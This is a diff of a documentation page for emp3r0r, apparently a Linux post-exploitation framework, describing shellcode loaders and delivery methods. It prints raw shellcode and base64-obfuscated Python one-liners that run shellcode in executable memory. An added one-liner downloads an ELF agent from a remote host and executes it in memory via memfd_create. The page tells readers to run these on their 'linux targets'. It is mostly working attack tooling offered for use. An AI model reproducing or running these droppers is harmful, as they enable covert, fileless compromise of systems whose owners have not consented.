@@ -1,15 +1,14 @@
 <!-- vim-markdown-toc GFM -->
 
-* [Shellcode](#shellcode)
+* [Shellcode loader](#shellcode-loader)
     * [msfvenom](#msfvenom)
-    * [Custom shellcode](#custom-shellcode)
-* [Shellcode delivery](#shellcode-delivery)
-    * [python](#python)
+    * [Shellcode delivery](#shellcode-delivery)
+* [Download an ELF and execute with memfd_create](#download-an-elf-and-execute-with-memfd_create)
 * [Thanks](#thanks)
 
 <!-- vim-markdown-toc -->
 
-## Shellcode
+## Shellcode loader
 
 ### msfvenom
 
@@ -31,17 +30,9 @@ Saved as: shellcode.bin
 
 Normally `lwp-download` is installed in every Linux distribution, if not, try `python`
 
-### Custom shellcode
-
-I plan to write a shellcode that implements HTTP download within itself
-
-Still learning, please submit a pull request if you want to help
-
-## Shellcode delivery
+### Shellcode delivery
 
 emp3r0r's shellcode delivery methods come from [https://blog.sektor7.net/#!res/2018/pure-in-memory-linux.md](https://blog.sektor7.net/#!res/2018/pure-in-memory-linux.md)
-
-### python
 
 > **Python** is a very popular interpreted programming language and, unlike GDB, is **commonly found in many default Linux deployments**.
 >
@@ -57,14 +48,26 @@ emp3r0r's shellcode delivery methods come from [https://blog.sektor7.net/#!res/2
 
 To use this dropper:
 
-```bash
+```text
 # first format your shellcode
 ❯ xxd -i shellcode.bin | grep 0x | tr -d '[:space:]' | tr -d ',' | sed 's/0x/\\x/g' | tee shellcode.txt
-\x48\x31\xc9\x48\x81\xe9\xeb\xff\xff\xff\x48\x8d\x05\xef\xff\xff\xff\x48\xbb\x81\x1a\xc7\x23\xdf\x9a\xf3\xe9\x48\x31\x58\x27\x48\x2d\xf8\xff\xff\xff\xe2\xf4\xeb\x21\x9f\xba\x97\x21\xdc\x8b\xe8\x74\xe8\x50\xb7\x9a\xa0\xa1\x08\xfd\xaf\x0e\xbc\x9a\xf3\xa1\x08\xfc\x95\xcb\xa5\x9a\xf3\xe9\xed\x6d\xb7\x0e\xbb\xf5\x84\x87\xed\x75\xa6\x47\xff\xf2\x87\x9d\xf1\x20\xe8\x0c\xee\xa3\xc1\xc7\xb0\x2c\xff\x0d\xee\xa8\xc1\xc7\xb0\x2a\xf4\x0c\xbe\xfd\x96\x87\xf5\x3a\xe8\x47\xba\xec\xdc\x9a\xe9\x77\xe8\x42\xb8\xff\x9d\x9d\xa1\x3c\xe1\x03\xbc\xf2\x9e\x86\xe5\x3a\xf0\x16\xea\xba\xdc\x8d\xe4\x6c\xe8\x50\xb7\xf7\xdc\x88\xe6\x7f\xa9\x57\xff\xbc\xd5\xc9\xae\x7e\xa2\x55\xf0\xe9\x9b\x84\xae\x7b\xa0\x46\xb1\xee\xc8\x9b\xec\x3a\xe8\x47\xba\xec\xdc\x9a\xe9\x77\xe8\x42\xb8\xff\x9d\x9d\xba\x1a\x91\x74\x97\x13...
 
 # put your shellcode into shellcode.txt
-❯ ./gen.py shellcode.txt
-echo "exec('CiMhL3Vzci9iaW4vcHl0aG9uMgoKaW1wb3J0IGN0eXBlcwppbXBvcnQgc3lzCmZyb20gY3R5cGVzLnV0aWwgaW1wb3J0IGZpbmRfbGlicmFyeQoKUFJPVF9SRUFEID0gMHgwMQpQUk9UX1dSSVRFID0gMHgwMgpQUk9UX0VYRUMgPSAweDA0Ck1BUF9QUklWQVRFID0gMFgwMgpNQVBfQU5PTllNT1VTID0gMFgyMApFTk9NRU0gPSAtMQoKU0hFTExDT0RFID0gIlx4NDhceDMxXHhjOVx4NDhceDgxXHhlOVx4ZWJceGZmXHhmZlx4ZmZceDQ4XHg4ZFx4MDVceGVmXHhmZlx4ZmZceGZmXHg0OFx4YmJceDgxXHgxYVx4YzdceDIzXHhkZlx4OWFceGYzXHhlOVx4NDhceDMxXHg1OFx4MjdceDQ4XHgyZFx4ZjhceGZmXHhmZlx4ZmZceGUyXHhmNFx4ZWJceDIxXHg5Zlx4YmFceDk3XHgyMVx4ZGNceDhiXHhlOFx4NzRceGU4XHg1MFx4YjdceDlhXHhhMFx4YTFceDA4XHhmZFx4YWZceDBlXHhiY1x4OWFceGYzXHhhMVx4MDhceGZjXHg5NVx4Y2JceGE1XHg5YVx4ZjNceGU5XHhlZFx4NmRceGI3XHgwZVx4YmJceGY1XHg4NFx4ODdceGVkXHg3NVx4YTZceDQ3XHhmZlx4ZjJceDg3XHg5ZFx4ZjFceDIwXHhlOFx4MGNceGVlXHhhM1x4YzFceGM3XHhiMFx4MmNceGZmXHgwZFx4ZWVceGE4XHhjMVx4YzdceGIwXHgyYVx4ZjRceDBjXHhiZVx4ZmRceDk2XHg4N1x4ZjVceDNhXHhlOFx4NDdceGJhXHhlY1x4ZGNceDlhXHhlOVx4NzdceGU4XHg0Mlx4YjhceGZmXHg5ZFx4OWRceGExXHgzY1x4ZTFceDAzXHhiY1x4ZjJceDllXHg4Nlx4ZTVceDNhXHhmMFx4MTZceGVhXHhiYVx4ZGNceDhkXHhlNFx4NmNceGU4XHg1MFx4YjdceGY3XHhkY1x4ODhceGU2XHg3Zlx4YTlceDU3XHhmZlx4YmNceGQ1XHhjOVx4YWVceDdlXHhhMlx4NTVceGYwXHhlOVx4OWJceDg0XHhhZVx4N2JceGEwXHg0Nlx4YjFceGVlXHhjOFx4OWJceGVjXHgzYVx4ZThceDQ3XHhiYVx4ZWNceGRjXHg5YVx4ZTlceDc3XHhlOFx4NDJceGI4XHhmZlx4OWRceDlkXHhiYVx4MWFceDkxXHg3NFx4OTdceDEzXHgxNVx4ZTZceDg0XHgxYVx4YzdceDIzXHhkZlx4OWFceGYzXHhlOSIKCmxpYmMgPSBjdHlwZXMuQ0RMTChmaW5kX2xpYnJhcnkoJ2MnKSkKCm1tYXAgPSBsaWJjLm1tYXAKbW1hcC5hcmd0eXBlcyA9IFtjdHlwZXMuY192b2lkX3AsIGN0eXBlcy5jX3NpemVfdCwKICAgICAgICAgICAgICAgICBjdHlwZXMuY19pbnQsIGN0eXBlcy5jX2ludCwgY3R5cGVzLmNfaW50LCBjdHlwZXMuY19zaXplX3RdCm1tYXAucmVzdHlwZSA9IGN0eXBlcy5jX3ZvaWRfcAoKcGFnZV9zaXplID0gY3R5cGVzLnB5dGhvbmFwaS5nZXRwYWdlc2l6ZSgpCnNjX3NpemUgPSBsZW4oU0hFTExDT0RFKQptZW1fc2l6ZSA9IHBhZ2Vfc2l6ZSAqICgxICsgc2Nfc2l6ZS9wYWdlX3NpemUpCgpjcHRyID0gbW1hcCgwLCBtZW1fc2l6ZSwgUFJPVF9SRUFEIHwgUFJPVF9XUklURSB8CiAgICAgICAgICAgIFBST1RfRVhFQywgTUFQX1BSSVZBVEUgfCBNQVBfQU5PTllNT1VTLAogICAgICAgICAgICAtMSwgMCkKCmlmIGNwdHIgPT0gRU5PTUVNOgogICAgc3lzLmV4aXQoIm1tYXAiKQoKaWYgc2Nfc2l6ZSA8PSBtZW1fc2l6ZToKICAgIGN0eXBlcy5tZW1tb3ZlKGNwdHIsIFNIRUxMQ09ERSwgc2Nfc2l6ZSkKICAgIHNjID0gY3R5cGVzLkNGVU5DVFlQRShjdHlwZXMuY192b2lkX3AsIGN0eXBlcy5jX3ZvaWRfcCkKICAgIGNhbGxfc2MgPSBjdHlwZXMuY2FzdChjcHRyLCBzYykKICAgIGNhbGxfc2MoTm9uZSkK'.decode('base64'))"|python
+❯ ./gen.py shellcode
+[?] shellcode hex string (eg. \x00\x01): \x48\x31\xc0\x48\x31\xff\xb0\x39\x0f\x05\x48\x83\xf8\x00\x7f\x6c\x48\x31\xc0\x48\x31\xff\xb0\x39\x0f\x05\x48\x83\xf8\x00\x74\x2c\x48\x31\xff\x48\x89\xc7\x48\x31\xf6\x48\x31\xd2\x4d\x31\xd2\x48\x31\xc0\xb0\x3d\x0f\x05\x48\x31\xc0\xb0\x23\x6a\x0a\x6a\x14\x48\x89\xe7\x48\x31\xf6\x48\x31\xd2\x0f\x05\xe2\xc4\x48\x31\xd2\x48\x31\xc0\x52\x50\x48\xbf\x73\x64\x66\x6e\x6d\x6c\x64\x73\x57\x48\xbf\x00\x00\x2f\x74\x6d\x70\x2f\x61\x57\x48\x83\xc4\x02\x48\x89\xe7\x52\x57\x48\x89\xe6\x6a\x3b\x58\x99\x0f\x05\xcd\x03
+echo "exec('CmltcG9ydCBjdHlwZXMKaW1wb3J0IHN5cwpmcm9tIGN0eXBlcy51dGlsIGltcG9ydCBmaW5kX2xpYnJhcnkKUFJPVF9SRUFEID0gMHgwMQpQUk9UX1dSSVRFID0gMHgwMgpQUk9UX0VYRUMgPSAweDA0Ck1BUF9QUklWQVRFID0gMFgwMgpNQVBfQU5PTllNT1VTID0gMFgyMApFTk9NRU0gPSAtMQpTSEVMTENPREUgPSAiXHg0OFx4MzFceGMwXHg0OFx4MzFceGZmXHhiMFx4MzlceDBmXHgwNVx4NDhceDgzXHhmOFx4MDBceDdmXHg2Y1x4NDhceDMxXHhjMFx4NDhceDMxXHhmZlx4YjBceDM5XHgwZlx4MDVceDQ4XHg4M1x4ZjhceDAwXHg3NFx4MmNceDQ4XHgzMVx4ZmZceDQ4XHg4OVx4YzdceDQ4XHgzMVx4ZjZceDQ4XHgzMVx4ZDJceDRkXHgzMVx4ZDJceDQ4XHgzMVx4YzBceGIwXHgzZFx4MGZceDA1XHg0OFx4MzFceGMwXHhiMFx4MjNceDZhXHgwYVx4NmFceDE0XHg0OFx4ODlceGU3XHg0OFx4MzFceGY2XHg0OFx4MzFceGQyXHgwZlx4MDVceGUyXHhjNFx4NDhceDMxXHhkMlx4NDhceDMxXHhjMFx4NTJceDUwXHg0OFx4YmZceDczXHg2NFx4NjZceDZlXHg2ZFx4NmNceDY0XHg3M1x4NTdceDQ4XHhiZlx4MDBceDAwXHgyZlx4NzRceDZkXHg3MFx4MmZceDYxXHg1N1x4NDhceDgzXHhjNFx4MDJceDQ4XHg4OVx4ZTdceDUyXHg1N1x4NDhceDg5XHhlNlx4NmFceDNiXHg1OFx4OTlceDBmXHgwNVx4Y2RceDAzIgpsaWJjID0gY3R5cGVzLkNETEwoZmluZF9saWJyYXJ5KCdjJykpCm1tYXAgPSBsaWJjLm1tYXAKbW1hcC5hcmd0eXBlcyA9IFtjdHlwZXMuY192b2lkX3AsIGN0eXBlcy5jX3NpemVfdCwKICAgICAgICAgICAgICAgICBjdHlwZXMuY19pbnQsIGN0eXBlcy5jX2ludCwgY3R5cGVzLmNfaW50LCBjdHlwZXMuY19zaXplX3RdCm1tYXAucmVzdHlwZSA9IGN0eXBlcy5jX3ZvaWRfcApwYWdlX3NpemUgPSBjdHlwZXMucHl0aG9uYXBpLmdldHBhZ2VzaXplKCkKc2Nfc2l6ZSA9IGxlbihTSEVMTENPREUpCm1lbV9zaXplID0gcGFnZV9zaXplICogKDEgKyBzY19zaXplL3BhZ2Vfc2l6ZSkKY3B0ciA9IG1tYXAoMCwgbWVtX3NpemUsIFBST1RfUkVBRCB8IFBST1RfV1JJVEUgfAogICAgICAgICAgICBQUk9UX0VYRUMsIE1BUF9QUklWQVRFIHwgTUFQX0FOT05ZTU9VUywKICAgICAgICAgICAgLTEsIDApCgppZiBjcHRyID09IEVOT01FTToKICAgIHN5cy5leGl0KCJtbWFwIikKCmlmIHNjX3NpemUgPD0gbWVtX3NpemU6CiAgICBjdHlwZXMubWVtbW92ZShjcHRyLCBTSEVMTENPREUsIHNjX3NpemUpCiAgICBzYyA9IGN0eXBlcy5DRlVOQ1RZUEUoY3R5cGVzLmNfdm9pZF9wLCBjdHlwZXMuY192b2lkX3ApCiAgICBjYWxsX3NjID0gY3R5cGVzLmNhc3QoY3B0ciwgc2MpCiAgICBjYWxsX3NjKE5vbmUpCg=='.decode('base64'))"|python
+
+
+Run this one liner on your linux targets
+```
+
+## Download an ELF and execute with memfd_create
+
+```text
+❯ ./gen.py memfd_exec
+[?] URL to your ELF binary: http://192.168.122.103/agent
+[?] argv array to run your ELF (eg. 'ls', '-lah', '/tmp'): './agent', '-help'
+echo "exec('CmltcG9ydCBjdHlwZXMKaW1wb3J0IHVybGxpYjIKZnJvbSBjdHlwZXMudXRpbCBpbXBvcnQgZmluZF9saWJyYXJ5CgpkID0gdXJsbGliMi51cmxvcGVuKCdodHRwOi8vMTkyLjE2OC4xMjIuMTAzL2FnZW50JykucmVhZCgpCmNvdW50ID0gbGVuKGQpCiMgbWVtZmRfY3JlYXRlCnN5c2NhbGwgPSBjdHlwZXMuQ0RMTChOb25lKS5zeXNjYWxsCnN5c2NhbGwucmVzdHlwZSA9IGN0eXBlcy5jX2ludApzeXNjYWxsLmFyZ3R5cGVzID0gW2N0eXBlcy5jX2xvbmcsIGN0eXBlcy5jX2NoYXJfcCwgY3R5cGVzLmNfdWludF0KZmQgPSBzeXNjYWxsKDMxOSwgJycsIDApCiMgd3JpdGUKc3lzY2FsbC5yZXN0eXBlID0gY3R5cGVzLmNfc3NpemVfdApzeXNjYWxsLmFyZ3R5cGVzID0gW2N0eXBlcy5jX2xvbmcsIGN0eXBlcy5jX2ludCwKICAgICAgICAgICAgICAgICAgICBjdHlwZXMuY192b2lkX3AsIGN0eXBlcy5jX3NpemVfdF0KcmVzID0gc3lzY2FsbCgxLCBmZCwgZCwgY291bnQpCiMgZXhlY3ZlCnN5c2NhbGwucmVzdHlwZSA9IGN0eXBlcy5jX2ludApzeXNjYWxsLmFyZ3R5cGVzID0gW2N0eXBlcy5jX2xvbmcsIGN0eXBlcy5jX2NoYXJfcCwgY3R5cGVzLlBPSU5URVIoCiAgICBjdHlwZXMuY19jaGFyX3ApLCBjdHlwZXMuUE9JTlRFUihjdHlwZXMuY19jaGFyX3ApXQpzdHJfYXJyID0gY3R5cGVzLmNfY2hhcl9wICogMgphcmd2ID0gc3RyX2FycigpCmFyZ3ZbOl0gPSBbJy4vYWdlbnQnLCAnLWhlbHAnXQpyZXMgPSBzeXNjYWxsKDU5LCAiL3Byb2Mvc2VsZi9mZC8iK3N0cihmZCksIGFyZ3YsIE5vbmUpCg=='.decode('base64'))"|python
 
 
 Run this one liner on your linux targets
@@ -74,4 +77,3 @@ Run this one liner on your linux targets
 
 - [ikotler](https://github.com/ikotler/shellcode)
 - [sektor7](https://blog.sektor7.net/#!res/2018/pure-in-memory-linux.md)
-
